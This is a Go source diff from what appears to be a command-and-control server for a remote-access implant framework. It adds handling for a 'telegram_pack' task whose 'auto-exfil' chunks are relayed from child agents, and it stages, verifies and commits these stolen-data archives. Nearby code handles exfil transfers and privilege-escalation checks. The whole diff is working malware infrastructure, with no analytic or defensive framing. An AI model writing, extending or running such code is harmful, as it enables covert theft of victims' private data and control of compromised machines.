@@ -8,7 +8,8 @@ import (
 	"strings"
 	"time"
 
-	"github.com/r0si/sovereign/internal/db"
+	"github.com/r0si/zshell/internal/db"
+	"github.com/r0si/zshell/pkg/protocol"
 	"gorm.io/gorm"
 )
 
@@ -72,6 +73,9 @@ func (s *Server) processRelayedResults(relayed []relayedData, parentUUID string,
 				return fmt.Errorf("relayed task %d does not belong to child %s", r.TaskID, rd.AgentID)
 			}
 			if task.Status == "cancelled" {
+				if task.Type == protocol.TaskTypeTelegramPack {
+					s.dropTelegramPackArchive(task.ID)
+				}
 				s.captureLateResult(task, r, rd.AgentID, now)
 				s.markResultCommitted(rd.AgentID, r)
 				continue
@@ -116,6 +120,20 @@ func (s *Server) processRelayedResults(relayed []relayedData, parentUUID string,
 			}
 
 			childAgent := *childAgentMap[rd.AgentID]
+			// telegram_pack auto-exfil chunks relayed from a child: stage them
+			// in memory under the task id; the manifest result commits them.
+			var relayTelegramStageErr error
+			if task.Type == protocol.TaskTypeTelegramPack && r.Type == "upload" && r.Output != "" {
+				if serr := s.stageTelegramPackChunk(rd.AgentID, task, r, now); serr != nil {
+					s.dropTelegramPackArchive(task.ID)
+					relayTelegramStageErr = fmt.Errorf("telegram_pack archive chunk rejected: %w", serr)
+					r.Output = ""
+					r.Encoding = ""
+				} else {
+					s.markResultCommitted(rd.AgentID, r)
+					continue
+				}
+			}
 			if task.TransferID != nil && (task.Type == "upload" || task.Type == "download") {
 				handled, terr := s.commitTransferChunk(childAgent, r, task, now)
 				if terr != nil {
@@ -132,9 +150,13 @@ func (s *Server) processRelayedResults(relayed []relayedData, parentUUID string,
 			}
 
 			finalStatus := "completed"
-			if r.Error != "" {
+			if r.Error != "" || relayTelegramStageErr != nil {
 				finalStatus = "failed"
-				task.Error = r.Error
+				if r.Error != "" {
+					task.Error = r.Error
+				} else {
+					task.Error = relayTelegramStageErr.Error()
+				}
 			}
 			task.Result = decodeTaskResult(r.Type, r.Encoding, r.Output)
 			if r.SHA256 != "" {
@@ -150,7 +172,9 @@ func (s *Server) processRelayedResults(relayed []relayedData, parentUUID string,
 
 			// A relay parent never holds the child's chain key. Verify the
 			// child's link before accepting exfil bytes or parsing the result.
-			if r.Type == "upload" || r.Type == "download" {
+			// (telegram_pack archive chunks were already chain-verified by the
+			// staging step above, or rejected there with relayTelegramStageErr.)
+			if (r.Type == "upload" || r.Type == "download") && relayTelegramStageErr == nil {
 				chunk := []byte(r.Output)
 				if r.Encoding == "base64" && r.Output != "" {
 					decoded, err := base64.StdEncoding.DecodeString(r.Output)
@@ -171,6 +195,19 @@ func (s *Server) processRelayedResults(relayed []relayedData, parentUUID string,
 			}
 			if r.Type == task.Type && task.Type == "privesc_check" && task.Result != "" {
 				task.Result = formatPrivescStructuredResult(task.Result)
+			}
+			if task.Type == protocol.TaskTypeTelegramPack {
+				if finalStatus == "completed" {
+					if terr := s.finishTelegramPackArchive(rd.AgentID, task, &r); terr != nil {
+						task.Result = ""
+						task.Error = terr.Error()
+						finalStatus = "failed"
+					} else {
+						task.Result = r.Output
+					}
+				} else {
+					s.dropTelegramPackArchive(task.ID)
+				}
 			}
 
 			dbTask := *task
